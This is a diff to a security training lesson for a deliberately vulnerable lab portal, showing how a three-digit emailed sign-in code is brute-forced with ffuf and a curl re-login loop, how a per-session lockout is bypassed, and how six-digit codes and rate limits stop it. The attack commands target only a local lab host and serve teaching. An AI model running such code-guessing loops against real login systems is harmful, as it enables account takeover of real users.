@@ -13,6 +13,25 @@ severity_reason: Guesses the sign-in code for an account whose password is known
 guide-1-field: customer
 guide-2-field: secret
 guide-2-submit: default
+guide-15-field: customer
+guide-16-field: secret
+guide-16-submit: default
+guide-1-why: Erik's username, in the Victim pane.
+guide-2-why: His password. "Check your email: Enter the 3-digit code we emailed to e•••@nordvik.example." A wrong code gets the form back for the next try.
+guide-3-why: The attacker has Erik's password (from the phishing lesson), not his mailbox. She signs in too: `303 -> …/login/code`, a session waiting for the code.
+guide-4-why: ffuf posts every code from 000 to 999 on that session, four at a time, and keeps the answer that redirects. Nothing counts the guesses: one code, found in seconds.
+guide-5-why: The session in the jar is signed in now. It goes to the attacker's page, which stands in for the attacker's own browser.
+guide-6-why: "Welcome back, erik.lund": his invoices, without his code. Erik got an email with a code he never asked for, and that is all.
+guide-7-why: Naive ends the sign-in after five wrong codes. The attacker signs in again.
+guide-8-why: The same ffuf finds nothing: after five guesses the sign-in is gone, and the other 995 go nowhere.
+guide-9-why: But each new sign-in mails the same code again. So the loop signs in again every five guesses: 200 sign-ins cover all 1,000 codes.
+guide-10-why: The jar's session got past the code. To the attacker's page.
+guide-11-why: "Welcome back, erik.lund". The limit was per sign-in, and signing in is free.
+guide-12-why: Fixed: six digits, five guesses per code, and at most three codes in 15 minutes. The attacker signs in.
+guide-13-why: ffuf finds nothing: no three-digit word is a six-digit code, and the first five guesses use the code up.
+guide-14-why: The sign-in loop finds nothing either: every sign-in gets a new code, and after the third in 15 minutes there are no more.
+guide-15-why: Erik himself, in the Victim pane.
+guide-16-why: "Too many sign-in attempts. Try again in 15 minutes.": fifteen guesses per quarter hour against a million codes.
 cheatsheet: https://cheatsheetseries.owasp.org/cheatsheets/Multifactor_Authentication_Cheat_Sheet.html
 source: portal/src/variants/mfa-code-brute-force
 ---
@@ -24,8 +43,9 @@ a code, and only the code opens the invoices. A stolen password alone should no 
 
 The attacker has Erik's password from the phishing lesson (A01, the open redirect), but not his
 mailbox. She doesn't need it. The code has three digits and nothing counts the guesses, so one
-pending sign-in can try all thousand codes. A second factor is only as strong as the number of
-guesses it allows.
+pending sign-in can try all thousand codes. Six digits would not save it: with no limit, a
+million codes is a million requests, under three hours at 100 a second. A second factor is only as
+strong as the number of guesses it allows.
 
 ## Demo
 
@@ -43,18 +63,19 @@ lingonberry-2021
 
 "Check your email: Enter the 3-digit code we emailed to e•••@nordvik.example." Try any code: "That
 code is wrong.", and the form is back for the next try. Now the attacker, with the same password,
-from the attacker box. Sign in and keep the cookie:
+from the attacker box:
 
 ```attacker-terminal
-curl -s -c ~/vulnerable.jar -o /dev/null -w '%{http_code} -> %{redirect_url}\n' -X POST http://portal:3000/v/mfa-code-brute-force/vulnerable/login -d customer=erik.lund -d secret=lingonberry-2021
+/opt/tools/portal-login.py mfa-code-brute-force/vulnerable erik.lund lingonberry-2021
 ```
 
-`303 -> …/login/code`: the password was right, and the session waits for the code. ffuf posts every
-code from `000` to `999` on that session, four at a time, and prints the one that answers with a
-redirect (`-mc 303`), which only the right code gets:
+`erik.lund: 303 -> /v/mfa-code-brute-force/vulnerable/login/code`: the password was right, and the
+session in `~/vulnerable.jar` waits for the code. ffuf posts every code from `000` to `999` on that
+session, four at a time, and prints the one that answers with a redirect (`-mc 303`), which only the
+right code gets:
 
 ```attacker-terminal
-ffuf -s -t 4 -w /opt/wordlists/codes-3.txt -u http://portal:3000/v/mfa-code-brute-force/vulnerable/login/code -X POST -H 'Content-Type: application/x-www-form-urlencoded' -H "Cookie: nordvik_portal_session=$(awk '$6=="nordvik_portal_session"{print $7}' ~/vulnerable.jar)" -d 'code=FUZZ' -mc 303
+ffuf -s -t 4 -w /opt/wordlists/codes-3.txt -u http://portal:3000/v/mfa-code-brute-force/vulnerable/login/code -X POST -H 'Content-Type: application/x-www-form-urlencoded' -b "$(/opt/tools/jar-cookie.py ~/vulnerable.jar)" -d 'code=FUZZ' -mc 303
 ```
 
 One code, found in seconds. The session in the jar is now signed in. Hand it to the attacker's page
@@ -68,7 +89,7 @@ and open it in the Victim pane, the attacker's own browser:
 phish/use-cookie-mfa-code-brute-force
 ```
 
-`Welcome back, erik.lund`: Erik's invoices, with no code of his. Erik got an email with a code he never
+"Welcome back, erik.lund": Erik's invoices, with no code of his. Erik got an email with a code he never
 asked for, and that is all.
 
 **2. Naive fix.** Switch to *Naive fix* (press `2`). Sign in as Erik in the Victim pane again and
@@ -76,13 +97,13 @@ enter five wrong codes: the fifth gets "Too many wrong codes. Sign in again." an
 attacker signs in:
 
 ```attacker-terminal
-curl -s -c ~/naive.jar -o /dev/null -w '%{http_code} -> %{redirect_url}\n' -X POST http://portal:3000/v/mfa-code-brute-force/naive/login -d customer=erik.lund -d secret=lingonberry-2021
+/opt/tools/portal-login.py mfa-code-brute-force/naive erik.lund lingonberry-2021
 ```
 
 and runs the same ffuf:
 
 ```attacker-terminal
-ffuf -s -t 4 -w /opt/wordlists/codes-3.txt -u http://portal:3000/v/mfa-code-brute-force/naive/login/code -X POST -H 'Content-Type: application/x-www-form-urlencoded' -H "Cookie: nordvik_portal_session=$(awk '$6=="nordvik_portal_session"{print $7}' ~/naive.jar)" -d 'code=FUZZ' -mc 303
+ffuf -s -t 4 -w /opt/wordlists/codes-3.txt -u http://portal:3000/v/mfa-code-brute-force/naive/login/code -X POST -H 'Content-Type: application/x-www-form-urlencoded' -b "$(/opt/tools/jar-cookie.py ~/naive.jar)" -d 'code=FUZZ' -mc 303
 ```
 
 Nothing: after five guesses the sign-in is gone, and the other 995 go nowhere. But each sign-in
@@ -103,43 +124,40 @@ i=0; for c in $(seq -w 000 999); do [ $((i % 5)) = 0 ] && curl -s -c ~/naive.jar
 phish/use-cookie-mfa-code-brute-force
 ```
 
-`Welcome back, erik.lund`. The limit was per sign-in, and signing in is free.
+"Welcome back, erik.lund". The limit was per sign-in, and signing in is free.
 
-**3. Fixed.** Switch to *Fixed* (press `3`). In the Victim pane Erik's code now has six digits. The
-attacker signs in:
+**3. Fixed.** Switch to *Fixed* (press `3`). Erik's code now has six digits, a code takes five guesses
+at most, and a customer gets three codes in 15 minutes. The attacker signs in:
 
 ```attacker-terminal
-curl -s -c ~/fixed.jar -o /dev/null -w '%{http_code} -> %{redirect_url}\n' -X POST http://portal:3000/v/mfa-code-brute-force/fixed/login -d customer=erik.lund -d secret=lingonberry-2021
+/opt/tools/portal-login.py mfa-code-brute-force/fixed erik.lund lingonberry-2021
 ```
 
 ffuf finds nothing (no three-digit word is a six-digit code, and the first five guesses use the code
 up):
 
 ```attacker-terminal
-ffuf -s -t 4 -w /opt/wordlists/codes-3.txt -u http://portal:3000/v/mfa-code-brute-force/fixed/login/code -X POST -H 'Content-Type: application/x-www-form-urlencoded' -H "Cookie: nordvik_portal_session=$(awk '$6=="nordvik_portal_session"{print $7}' ~/fixed.jar)" -d 'code=FUZZ' -mc 303
+ffuf -s -t 4 -w /opt/wordlists/codes-3.txt -u http://portal:3000/v/mfa-code-brute-force/fixed/login/code -X POST -H 'Content-Type: application/x-www-form-urlencoded' -b "$(/opt/tools/jar-cookie.py ~/fixed.jar)" -d 'code=FUZZ' -mc 303
 ```
 
-The jar's session is still waiting for a code. Hand it to the attacker's page and open it in the Victim
-pane:
-
-```attacker-terminal
-/opt/tools/jar-cookie.py ~/fixed.jar nordvik_portal_session | /opt/tools/use-cookie.py mfa-code-brute-force/fixed
-```
-
-```attacker-web
-phish/use-cookie-mfa-code-brute-force
-```
-
-The portal sends the session back to the sign-in page: the five guesses used the code up, and the session
-never got past it. The sign-in loop finds nothing either:
+The sign-in loop finds nothing either:
 
 ```attacker-terminal
 i=0; for c in $(seq -w 000 999); do [ $((i % 5)) = 0 ] && curl -s -c ~/fixed.jar -o /dev/null -X POST http://portal:3000/v/mfa-code-brute-force/fixed/login -d customer=erik.lund -d secret=lingonberry-2021; i=$((i+1)); curl -s -b ~/fixed.jar -o /dev/null -w "%{http_code} $c\n" -X POST http://portal:3000/v/mfa-code-brute-force/fixed/login/code -d code=$c | grep '^303' && break; done
 ```
 
 Every sign-in gets a new code, and after the third in 15 minutes there are no more. The loop sends
-its sign-ins to `/dev/null`, so the refusal is silent here; sign in as Erik in the Victim pane now to
-see it: "Too many sign-in attempts. Try again in 15 minutes." Fifteen guesses per quarter hour against a
+its sign-ins to `/dev/null`, so the refusal is silent there. Erik signs in, in the Victim pane:
+
+```victim
+erik.lund
+```
+
+```victim
+lingonberry-2021
+```
+
+"Too many sign-in attempts. Try again in 15 minutes." Fifteen guesses per quarter hour against a
 million codes.
 
 ## Why
